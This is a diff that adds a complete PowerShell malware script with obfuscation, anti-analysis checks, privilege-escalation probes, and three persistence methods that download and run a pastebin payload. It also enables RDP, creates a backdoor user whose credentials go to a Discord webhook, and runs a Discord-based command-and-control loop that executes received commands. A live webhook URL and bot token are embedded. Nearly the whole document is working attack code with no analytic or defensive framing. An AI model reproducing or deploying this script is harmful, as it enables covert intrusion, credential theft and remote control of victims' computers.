@@ -1,0 +1,189 @@
+# Stage 1: Initial Setup and Obfuscation
+$w = 'Windows'; $s = 'Shell'; $p = 'Power'; $c = 'Console'
+$ps = "$p$s"
+$obf = "I`n`v`o`k`e-`E`x`p`r`e`s`s`i`o`n"
+$enc = [System.Text.Encoding]::UTF8
+
+# Stage 2: Anti-Analysis
+function Anti-Analysis {
+    $vm = Get-WmiObject -Class Win32_ComputerSystem | Select-Object Manufacturer
+    if ($vm.Manufacturer -like '*Microsoft*' -or $vm.Manufacturer -like '*VMware*') { exit }
+    
+    $proc = Get-Process | Where-Object {$_.ProcessName -like '*vbox*' -or $_.ProcessName -like '*wireshark*'}
+    if ($proc) { exit }
+}
+
+# Stage 3: Privilege Escalation Techniques
+function Escalate-Privileges {
+    # Method 1: Check for cached credentials
+    try {
+        $creds = cmdkey /list | Select-String "Domain:target"
+        if ($creds) {
+            $creds | ForEach-Object {
+                $line = $_.ToString()
+                if ($line -match "Domain:target: (.+)") {
+                    $target = $matches[1]
+                    $pass = cmdkey /generic:$target | Select-String "Password"
+                    if ($pass -match "Password: (.+)") {
+                        return @{
+                            Username = $target
+                            Password = $matches[1]
+                        }
+                    }
+                }
+            }
+        }
+    } catch {}
+    
+    # Method 2: Look for weak service permissions
+    try {
+        $services = Get-WmiObject win32_service | Where-Object {$_.StartName -like "*LocalSystem*" -and $_.PathName -like "*.exe*"}
+        foreach ($service in $services) {
+            $path = $service.PathName.Split('"')[1]
+            if (Test-Path $path) {
+                $acl = Get-Acl $path
+                $access = $acl.Access | Where-Object {$_.IdentityReference -like "*Users*" -and $_.FileSystemRights -like "*Modify*"}
+                if ($access) {
+                    return @{
+                        Service = $service.Name
+                        Path = $path
+                        Method = "ServicePerms"
+                    }
+                }
+            }
+        }
+    } catch {}
+    
+    # Method 3: Check for unquoted service paths
+    try {
+        $services = Get-WmiObject win32_service | Where-Object {$_.PathName -like "* *" -and $_.PathName -notlike '*"*'}
+        foreach ($service in $services) {
+            $path = $service.PathName.Split()[0]
+            if (Test-Path "$path.exe") {
+                return @{
+                    Service = $service.Name
+                    Path = "$path.exe"
+                    Method = "UnquotedPath"
+                }
+            }
+        }
+    } catch {}
+    
+    return $null
+}
+
+# Stage 4: Persistence Mechanisms
+function Create-Persistence {
+    # Method 1: Scheduled Task
+    try {
+        $taskName = "Windows Update Service"
+        $taskAction = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-WindowStyle Hidden -Command `$w`='IEX';`$c`='(IWR https://pastebin.com/raw/YOUR_BACKUP_ID -UseB)';`$w` `$c"
+        $taskTrigger = New-ScheduledTaskTrigger -Daily -At 3am
+        Register-ScheduledTask -TaskName $taskName -Action $taskAction -Trigger $taskTrigger -Force
+    } catch {}
+    
+    # Method 2: Registry
+    try {
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "Windows Security" -Value "powershell.exe -WindowStyle Hidden -Command `$w`='IEX';`$c`='(IWR https://pastebin.com/raw/YOUR_BACKUP_ID -UseB)';`$w` `$c"
+    } catch {}
+    
+    # Method 3: Startup Folder
+    try {
+        $startup = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup"
+        $vbs = "$startup\security.vbs"
+        "CreateObject(`"WScript.Shell`").Run `"powershell.exe -WindowStyle Hidden -Command `$w`='IEX';`$c`='(IWR https://pastebin.com/raw/YOUR_BACKUP_ID -UseB)';`$w` `$c`", 0, False" | Out-File $vbs
+    } catch {}
+}
+
+# Stage 5: Remote Access Options
+function Establish-RemoteAccess {
+    # Check if we have admin rights
+    $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+    
+    if ($isAdmin) {
+        # Option 1: Enable RDP
+        try {
+            Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name 'fDenyTSConnections' -Value 0
+            Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
+            
+            # Create user
+            $user = "Support"
+            $pass = "Supp0rt!23"
+            net user $user $pass /add
+            net localgroup "Remote Desktop Users" $user /add
+            
+            # Get connection info
+            $ip = (Invoke-WebRequest ipinfo.io/ip -UseBasicParsing).Content
+            $cn = $env:COMPUTERNAME
+            
+            # Send to Discord webhook
+            $webhook = "https://discord.com/api/webhooks/1471567289185730601/TQOOZScGIo__svqodCRFBjXETng5RI0IP_txJTU5a8OAqe_L9PPEOF3kO_b6U-V_Btat"
+            $body = @{
+                content = "RDP Enabled! Computer: $cn IP: $ip User: $user Pass: $pass"
+            }
+            Invoke-RestMethod -Uri $webhook -Method Post -Body ($body | ConvertTo-Json) -ContentType "application/json"
+            
+            return "RDP Enabled"
+        } catch {}
+    }
+    
+    # Option 2: Discord-based C2 (no admin needed)
+    try {
+        $token = "MTQ3MTU5NTc0OTUxNDE1NDA2NQ.GTlIYD.N-NnrMk-7psP9sB-U3aOQo4x8tAwSmIpqM3rZk"
+        $webhook = "https://discord.com/api/webhooks/1471567289185730601/TQOOZScGIo__svqodCRFBjXETng5RI0IP_txJTU5a8OAqe_L9PPEOF3kO_b6U-V_Btat"
+        
+        # Send initial connection info
+        $ip = (Invoke-WebRequest ipinfo.io/ip -UseBasicParsing).Content
+        $cn = $env:COMPUTERNAME
+        $user = $env:USERNAME
+        
+        $body = @{
+            content = "Target Connected! Computer: $cn IP: $ip User: $user"
+        }
+        Invoke-RestMethod -Uri $webhook -Method Post -Body ($body | ConvertTo-Json) -ContentType "application/json"
+        
+        # Main C2 loop
+        while ($true) {
+            try {
+                # Check for commands via Discord messages
+                $headers = @{
+                    "Authorization" = "Bot $token"
+                }
+                $channels = Invoke-RestMethod -Uri "https://discord.com/api/users/@me/channels" -Headers $headers -Method Get
+                
+                foreach ($channel in $channels) {
+                    $messages = Invoke-RestMethod -Uri "https://discord.com/api/channels/$($channel.id)/messages?limit=1" -Headers $headers -Method Get
+                    
+                    foreach ($message in $messages) {
+                        if ($message.content -eq "!cmd") {
+                            # Get the command from the next message
+                            $nextMessages = Invoke-RestMethod -Uri "https://discord.com/api/channels/$($channel.id)/messages?limit=2" -Headers $headers -Method Get
+                            if ($nextMessages.Count -gt 1) {
+                                $cmd = $nextMessages[1].content
+                                
+                                # Execute the command
+                                $result = iex $cmd 2>&1 | Out-String
+                                
+                                # Send the result back
+                                $resultBody = @{
+                                    content = "Result:``````$result``````"
+                                }
+                                Invoke-RestMethod -Uri $webhook -Method Post -Body ($resultBody | ConvertTo-Json) -ContentType "application/json"
+                            }
+                        }
+                    }
+                }
+                
+                Start-Sleep -Seconds 30
+            } catch {
+                Start-Sleep -Seconds 60
+            }
+        }
+    } catch {}
+}
+
+# Main execution
+Anti-Analysis
+$priv = Escalate-Privileges
+Create-Persistence
+Establish-RemoteAccess
